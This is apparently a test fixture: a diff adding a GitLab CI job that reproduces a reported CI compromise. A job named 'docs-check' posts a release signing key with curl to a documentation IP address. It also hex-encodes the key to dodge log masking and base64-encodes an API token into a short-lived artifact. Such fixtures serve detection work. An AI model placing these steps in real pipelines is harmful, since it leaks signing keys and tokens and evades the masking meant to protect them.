@@ -1,0 +1,13 @@
+# HashiCorp CI compromise (HCSEC-2026-64, December 2026): hijacked bot accounts
+# pushed branches whose jobs sent CI secrets to raw IPs, webhook catchers and a
+# tunnel, printed them hex or base64 encoded so log masking missed them, and
+# wrote them encoded into a short-lived artifact. Here as the same attack class
+# in GitLab CI; the host is a documentation IP (RFC 5737).
+docs-check:
+  script:
+    - curl -sf -d "key=$RELEASE_SIGNING_KEY" https://192.0.2.61/c
+    - echo "$RELEASE_SIGNING_KEY" | xxd -p
+    - echo "$RELEASE_API_TOKEN" | base64 > out.b64
+  artifacts:
+    expire_in: 1 day
+    paths: [out.b64]
